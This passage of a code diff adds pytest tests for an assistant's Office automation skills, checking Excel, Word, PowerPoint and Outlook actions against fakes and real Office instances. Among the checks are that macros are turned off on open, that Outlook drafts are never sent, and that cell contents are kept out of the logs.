+    assert run("office.excel_read", ctx).ok  # two rejections, then it answers
+    monkeypatch.setattr(office, "BUSY_WAIT_S", 0.3)
+    app.busy = 100
+    r = run("office.excel_read", ctx)
+    assert not r.ok and "Excel is busy" in r.summary and "dialog box" in r.summary
+
+
+def test_office_not_installed(com, ctx):
+    com.not_installed.add(office.EXCEL)
+    r = run("office.excel_new", ctx)
+    assert not r.ok and r.summary == "Excel is not installed on this PC."
+    r = run("office.excel_list", ctx)
+    assert not r.ok and r.summary == "Excel is not installed on this PC."
+
+
+def test_com_errors_become_plain_sentences(com, ctx, monkeypatch):
+    app = FakeExcel()
+    app.add_book().sheets[0].set(1, 1, "x")
+    com.running[office.EXCEL] = app
+
+    def boom(*_a):
+        raise FakeComError(0x800A03EC, "Cannot change part of a merged cell.")
+
+    monkeypatch.setattr(FakeSheet, "ListObjects", property(lambda self: SimpleNamespace(Add=boom, Count=0)))
+    r = run("office.excel_table", ctx)
+    assert not r.ok and r.summary == "Excel could not do that: Cannot change part of a merged cell."
+    assert r.error == r.summary
+
+
+def test_read_is_capped_and_plain(com, ctx):
+    app = FakeExcel()
+    ws = app.add_book().sheets[0]
+    for r in range(1, 301):
+        for c in range(1, 61):
+            ws.set(r, c, r * 1000 + c)
+    ws.set(1, 1, dt.datetime(2024, 5, 1))
+    com.running[office.EXCEL] = app
+    r = run("office.excel_read", ctx)
+    assert r.ok and r.data["range"] == "A1:AX200" and r.data["truncated"]
+    assert r.data["total_range"] == "A1:BH300" and len(r.data["values"]) == 200 and len(r.data["values"][0]) == 50
+    assert r.data["values"][0][0] == "2024-05-01" and r.data["values"][1][1] == 2002
+    assert "read more with a range" in r.summary
+    r = run("office.excel_read", ctx, range="B2")
+    assert r.data["values"] == [[2002]] and not r.data["truncated"]
+
+
+def test_read_empty_sheet_and_closed_excel(com, ctx):
+    r = run("office.excel_read", ctx)
+    assert not r.ok and r.summary == "Excel is not open." and com.created == []
+    app = FakeExcel()
+    app.add_book()
+    com.running[office.EXCEL] = app
+    r = run("office.excel_read", ctx)
+    assert r.ok and r.data["values"] == [] and "is empty" in r.summary
+
+
+def _data_sheet(com) -> FakeSheet:
+    app = FakeExcel()
+    ws = app.add_book("Data.xlsx").sheets[0]
+    rows = [["Name", "Age", "Amount"], ["Ana", 31, 10.0], ["Omar", 25, 30.0], ["Lena", 40, 20.0]]
+    for i, row in enumerate(rows, 1):
+        for j, v in enumerate(row, 1):
+            ws.set(i, j, v)
+    ws.bold.update({(1, 1), (1, 2), (1, 3)})
+    com.running[office.EXCEL] = app
+    return ws
+
+
+def test_formula_column(com, ctx):
+    ws = _data_sheet(com)
+    r = run("office.excel_formula_column", ctx, header="Double", formula="=C2*2")
+    assert r.ok and r.data["column"] == "D" and r.data["range"] == "D2:D4"
+    assert ws.grid[(1, 4)] == "Double" and ws.formulas == {"D2:D4": "=C2*2"} and (1, 4) in ws.bold
+    r = run("office.excel_formula_column", ctx, header="Again", formula="=C2*3", column="D")
+    assert not r.ok and "already has data" in r.summary
+    r = run("office.excel_formula_column", ctx, header="H", formula="C2*2")
+    assert not r.ok and "starts with =" in r.summary
+
+
+def test_table_sort_and_chart(com, ctx):
+    ws = _data_sheet(com)
+    r = run("office.excel_table", ctx, style="TableStyleMedium2", name="People")
+    assert r.ok and r.data["range"] == "A1:C4" and ws.tables[0].TableStyle == "TableStyleMedium2"
+    assert ws.tables[0].Name == "People" and ws.tables[0].header == office._XL_YES
+    r = run("office.excel_sort", ctx, column="age", order="descending")
+    assert r.ok and r.data["column"] == "B" and ws.sorted == ("B2:B4", office._XL_DESCENDING)
+    assert [ws.grid[(i, 1)] for i in (2, 3, 4)] == ["Lena", "Ana", "Omar"] and ws.grid[(1, 1)] == "Name"
+    r = run("office.excel_sort", ctx, column="C")
+    assert r.ok and [ws.grid[(i, 3)] for i in (2, 3, 4)] == [10.0, 20.0, 30.0]
+    r = run("office.excel_sort", ctx, column="Height")
+    assert not r.ok and r.summary == "No column is called Height."
+    r = run("office.excel_chart", ctx, type="line", title="Ages", range="A1:B4")
+    assert r.ok and r.data["chart"] == "Chart 1"
+    chart = ws.charts[0].Chart
+    assert chart.source == "A1:B4" and chart.ChartType == office.CHART_TYPES["line"] and chart.ChartTitle.Text == "Ages"
+    assert ws.charts[0].position[0] > 48.0 * 2  # placed right of the data
+
+
+def test_save_as_xlsx_csv_pdf_and_in_place(com, ctx, tmp_path):
+    ws = _data_sheet(com)
+    book = ws.book
+    r = run("office.excel_save", ctx)
+    assert not r.ok and "never been saved" in r.summary
+    r = run("office.excel_save", ctx, path="out.xlsx")
+    assert r.ok and (tmp_path / "Documents" / "out.xlsx").exists()
+    assert book.saved_as[-1][1:] == (office._XL_OPENXML, False)  # alerts off while saving
+    assert com.running[office.EXCEL].DisplayAlerts is True  # and back on afterwards
+    r = run("office.excel_save", ctx, path="out", format="csv")
+    assert r.ok and list(csv.reader(open(tmp_path / "Documents" / "out.csv", encoding="utf-8")))[0] == \
+        ["Name", "Age", "Amount"]
+    assert len(com.running[office.EXCEL].books) == 1 and book.Name == "out.xlsx"  # the copy was closed
+    r = run("office.excel_save", ctx, path="Documents\\out.pdf")
+    assert r.ok and (tmp_path / "Documents" / "out.pdf").exists()
+    r = run("office.excel_save", ctx)
+    assert r.ok and r.summary == "Saved out.xlsx."
+    r = run("office.excel_save", ctx, path="nofolder\\x.xlsx")
+    assert not r.ok and "does not exist" in r.summary
+
+
+def test_open_turns_macros_off(com, ctx, tmp_path):
+    f = tmp_path / "Documents" / "Budget.xlsm"
+    f.write_text("x")
+    r = run("office.excel_open", ctx, path="Budget.xlsm")
+    assert r.ok, r.summary
+    app = com.running[office.EXCEL]
+    assert app.opened == [(str(f), 0, office._MSO_FORCE_DISABLE)] and app.AutomationSecurity == 1
+    r = run("office.excel_open", ctx, path="Budget.xlsm")
+    assert r.ok and r.data["already_open"] and len(app.opened) == 1
+    r = run("office.excel_open", ctx, path="missing.xlsx")
+    assert not r.ok and "no file" in r.summary
+    (tmp_path / "Documents" / "x.exe").write_text("x")
+    assert not run("office.excel_open", ctx, path="x.exe").ok
+
+
+def test_list_workbooks(com, ctx):
+    assert run("office.excel_list", ctx).summary == "Excel is not open."
+    assert com.created == []  # listing never starts Excel
+    app = FakeExcel()
+    app.add_book("PERSONAL.XLSB")
+    app.add_book("Budget.xlsx").sheets.append(FakeSheet(app.books[1], "Q2"))
+    com.running[office.EXCEL] = app
+    r = run("office.excel_list", ctx)
+    assert r.ok and r.summary == "Excel has 1 workbook open."
+    assert r.data["workbooks"] == [{"name": "Budget.xlsx", "path": "", "sheets": ["Sheet1", "Q2"],
+                                    "active_sheet": "Sheet1", "saved": True, "active": True}]
+
+
+def test_nothing_is_logged_from_the_cells(com, ctx, caplog):
+    caplog.set_level("DEBUG", logger="vayke.skills")
+    run("office.excel_new", ctx, values=[["SECRET-CELL", "token-123"]], sheet="Private")
+    run("office.word_new", ctx, text="SECRET-PARAGRAPH")
+    assert "SECRET" not in caplog.text and "token-123" not in caplog.text
+
+
+# =========================================================================== Word, PowerPoint, Outlook with fakes
+
+
+def test_word_new_with_headings(com, ctx):
+    r = run("office.word_new", ctx, paragraphs=[{"style": "Title", "text": "Report"},
+                                                {"style": "heading 1", "text": "Intro"},
+                                                {"text": "Line one\nLine two"},
+                                                {"style": "bullet", "text": "Point"}])
+    assert r.ok and r.summary == "Created Document1 in Word with 5 paragraphs."
+    doc = com.running[office.WORD].docs[0]
+    assert doc.paras == [["Report", -63], ["Intro", -2], ["Line one", -1], ["Line two", -1], ["Point", -49]]
+    word = com.running[office.WORD]
+    assert word.Visible and word.activated and com.fronted == [777]
+
+
+def test_word_append_replace_save(com, ctx, tmp_path):
+    run("office.word_new", ctx, paragraphs=[{"style": "Heading 1", "text": "Title"}])
+    r = run("office.word_append", ctx, text="Hello cat\nThe Cat sat")
+    assert r.ok and r.data["paragraphs"] == 2
+    doc = com.running[office.WORD].docs[0]
+    assert [p[0] for p in doc.paras] == ["Title", "Hello cat", "The Cat sat"]
+    assert doc.paras[1][1] == -1  # appended text does not inherit the heading
+    r = run("office.word_replace", ctx, find="cat", replace="dog", match_case=True)
+    assert r.ok and r.data["replaced"] == 1 and r.summary == "Replaced 1 match in Document1."
+    assert doc.find_calls[-1] == ("cat", True, False, "dog", 2)
+    r = run("office.word_replace", ctx, find="zebra", replace="x")
+    assert r.ok and r.data["replaced"] == 0 and len(doc.find_calls) == 1
+    r = run("office.word_save", ctx, path="memo")
+    assert r.ok and (tmp_path / "Documents" / "memo.docx").exists()
+    assert doc.saved[-1][1:] == (office._WD_FORMAT_DOCX, office._WD_ALERTS_NONE)
+    r = run("office.word_save", ctx, path="memo.pdf")
+    assert r.ok and doc.saved[-1][1] == office._WD_EXPORT_PDF
+    assert com.running[office.WORD].DisplayAlerts == -1
+
+
+def test_word_needs_an_open_document(com, ctx):
+    r = run("office.word_append", ctx, text="x")
+    assert not r.ok and r.summary == "Word is not open."
+    com.running[office.WORD] = FakeWord()
+    r = run("office.word_append", ctx, text="x")
+    assert not r.ok and r.summary == "No document is open in Word."
+    assert not run("office.word_new", ctx).ok  # no text
+
+
+def test_powerpoint_slides(com, ctx):
+    r = run("office.ppt_new", ctx, slides=[{"title": "Plan", "subtitle": "2025"},
+                                           {"title": "Goals", "bullets": ["Grow", "Hire"]},
+                                           {"title": "Questions?"}])
+    assert r.ok and r.summary == "Created Presentation1 in PowerPoint with 3 slides."
+    app = com.running[office.POWERPOINT]
+    deck = app.decks[0]
+    assert app.Visible == office._MSO_TRUE and deck.with_window == office._MSO_TRUE
+    layouts = [s.layout for s in deck.slides]
+    assert layouts == [office._PP_LAYOUT_TITLE, office._PP_LAYOUT_TEXT, office._PP_LAYOUT_TITLE_ONLY]
+    texts = [[h.TextFrame.TextRange.Text for h in s.Shapes.Placeholders.items] for s in deck.slides]
+    assert texts == [["Plan", "2025"], ["Goals", "Grow\rHire"], ["Questions?", ""]]
+    assert not run("office.ppt_new", ctx, slides=[]).ok
+
+
+def test_outlook_draft_is_displayed_never_sent(com, ctx, tmp_path):
+    f = tmp_path / "Documents" / "report.pdf"
+    f.write_text("x")
+    r = run("office.outlook_draft", ctx, to=["a@example.com", "b@example.com"], cc=["c@example.com"],
+            subject="Report", body="Hi,\nattached.", attachments=["report.pdf"])
+    assert r.ok and "not been sent" in r.summary
+    mail = com.running[office.OUTLOOK].mails[0]
+    assert (mail.To, mail.CC, mail.Subject, mail.Body) == ("a@example.com; b@example.com", "c@example.com", "Report",
+                                                           "Hi,\nattached.")
+    assert mail.files == [str(f)] and mail.displayed is False
+    assert r.data == {"to": 2, "cc": 1, "bcc": 0, "attachments": 1}
+    r = run("office.outlook_draft", ctx, to=["a@example.com"], attachments=["missing.pdf"])
+    assert not r.ok and "no file to attach" in r.summary and len(com.running[office.OUTLOOK].mails) == 1
+
+
+# =========================================================================== the COM thread
+
+
+def test_com_thread_runs_jobs_on_one_thread_and_survives_a_stuck_call():
+    if sys.platform != "win32":
+        pytest.skip("Windows only")
+    import threading
+
+    thread = office._ComThread()
+    try:
+        names = {thread.call(lambda: threading.current_thread().name, 5) for _ in range(3)}
+        assert len(names) == 1 and next(iter(names)).startswith("vayke-office")
+        with pytest.raises(office.OfficeError, match="did not answer in time"):
+            thread.call(lambda: time.sleep(1.0), 0.2)
+        assert thread.call(lambda: threading.current_thread().name, 5) not in names  # a fresh thread took over
+        with pytest.raises(office.OfficeError, match="could not do that"):
+            thread.call(lambda: 1 / 0, 5)
+    finally:
+        thread.close()
+
+
+# =========================================================================== real Office (own invisible instances)
+
+
+def _installed(progid: str) -> bool:
+    if sys.platform != "win32":
+        return False
+    import winreg
+
+    try:
+        with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, progid + "\\CLSID"):
+            return True
+    except OSError:
+        return False
+
+
+def _gone(pid: int) -> bool:
+    k = ctypes.WinDLL("kernel32")
+    k.OpenProcess.restype = ctypes.c_void_p
+    k.WaitForSingleObject.argtypes = [ctypes.c_void_p, ctypes.c_uint32]
+    k.CloseHandle.argtypes = [ctypes.c_void_p]
+    h = k.OpenProcess(0x00100000, False, pid)
+    if not h:
+        return True
+    try:
+        return k.WaitForSingleObject(h, 0) == 0
+    finally:
+        k.CloseHandle(h)
+
+
+@pytest.fixture
+def private_com():
+    layer = office.RealCom(private=True)
+    previous = office.use_com_layer(layer)
+    yield layer
+    layer.shutdown()
+    office.use_com_layer(previous)
+    for pid in layer.pids:
+        assert _gone(pid), "a private Office instance was left running"
+
+
+@pytest.mark.skipif(not _installed("Excel.Application"), reason="real Office: Excel is not installed")
+def test_real_excel_fill_read_save(private_com, ctx, tmp_path):
+    values = [["Name", "Age", "City", "Amount"]] + [[f"Person {i}", 20 + i, "Cairo", i * 2.5] for i in range(50)]
+    t0 = time.perf_counter()
+    r = run("office.excel_new", ctx, values=values, header=True, sheet="Data")
+    first = time.perf_counter() - t0
+    assert r.ok, r.summary
+    assert r.data["range"] == "A1:D51" and private_com.pids
+    t0 = time.perf_counter()
+    r = run("office.excel_fill", ctx, values=values, sheet="Again", header=True)
+    fill = time.perf_counter() - t0
+    assert r.ok, r.summary
+    print(f"\n[real Excel] new workbook + 51x4 fill: {first * 1000:.0f} ms (starting Excel included); "
+          f"51x4 fill into the open workbook: {fill * 1000:.0f} ms (inside Excel {r.data['ms']} ms)")
+    r = run("office.excel_read", ctx, sheet="Data")
+    assert r.ok and r.data["range"] == "A1:D51"
+    assert r.data["values"][0] == ["Name", "Age", "City", "Amount"]
+    assert r.data["values"][50] == ["Person 49", 69, "Cairo", 122.5]
+    r = run("office.excel_new", ctx, generate={"kind": "sales", "rows": 20}, columns=["date", "product", "qty",
+                                                                                      "price", "total"])
+    assert r.ok
+    r = run("office.excel_read", ctx, range="A1:E3")
+    assert r.data["values"][1][4] == round(r.data["values"][1][2] * r.data["values"][1][3], 2)  # live formula
+    assert len(r.data["values"][1][0]) == 10  # a real date, shown as yyyy-mm-dd
+    r = run("office.excel_save", ctx, path=str(tmp_path / "real.xlsx"))
+    assert r.ok and (tmp_path / "real.xlsx").stat().st_size > 1000
+    r = run("office.excel_save", ctx, path=str(tmp_path / "real.csv"))
+    assert r.ok and (tmp_path / "real.csv").read_text(encoding="utf-8-sig").startswith("Date,Product,Units")
+    r = run("office.excel_list", ctx)
+    assert r.ok and len(r.data["workbooks"]) == 2
+
+
+@pytest.mark.skipif(not _installed("Word.Application"), reason="real Office: Word is not installed")
+def test_real_word_new_append_replace_save(private_com, ctx, tmp_path):
+    if office.process_running("WINWORD.EXE"):
+        pytest.skip("Word is open; Windows would hand back the user's own Word")
+    t0 = time.perf_counter()
+    r = run("office.word_new", ctx, paragraphs=[{"style": "Title", "text": "Test report"},
+                                                {"style": "Heading 1", "text": "Intro"},
+                                                {"text": "The cat sat."}])
+    assert r.ok, r.summary
+    r = run("office.word_append", ctx, text="Another cat.\nEnd.")
+    assert r.ok and r.data["paragraphs"] == 2
+    r = run("office.word_replace", ctx, find="cat", replace="dog", whole_word=True)
+    assert r.ok and r.data["replaced"] == 2
+    r = run("office.word_save", ctx, path=str(tmp_path / "real.docx"))
+    assert r.ok and (tmp_path / "real.docx").stat().st_size > 1000
+    r = run("office.word_save", ctx, path=str(tmp_path / "real.pdf"))
+    assert r.ok and (tmp_path / "real.pdf").read_bytes()[:4] == b"%PDF"
+    print(f"\n[real Word] new, append, replace, save docx and pdf: {(time.perf_counter() - t0) * 1000:.0f} ms")
+
+
+@pytest.mark.skipif(not _installed("PowerPoint.Application"), reason="real Office: PowerPoint is not installed")
+def test_real_powerpoint_new_save(private_com, ctx, tmp_path):
+    if office.process_running("POWERPNT.EXE"):
+        pytest.skip("PowerPoint is open; Windows would hand back the user's own PowerPoint")
+    r = run("office.ppt_new", ctx, slides=[{"title": "Plan", "subtitle": "Test"},
+                                           {"title": "Goals", "bullets": ["One", "Two"]}])
+    assert r.ok, r.summary
+    r = run("office.ppt_save", ctx, path=str(tmp_path / "real.pptx"))
+    assert r.ok and (tmp_path / "real.pptx").stat().st_size > 1000
+
+
+def test_private_mode_never_uses_outlook(private_com, ctx):
+    r = run("office.outlook_draft", ctx, to=["a@example.com"], subject="x")
+    assert not r.ok and "test mode" in r.summary
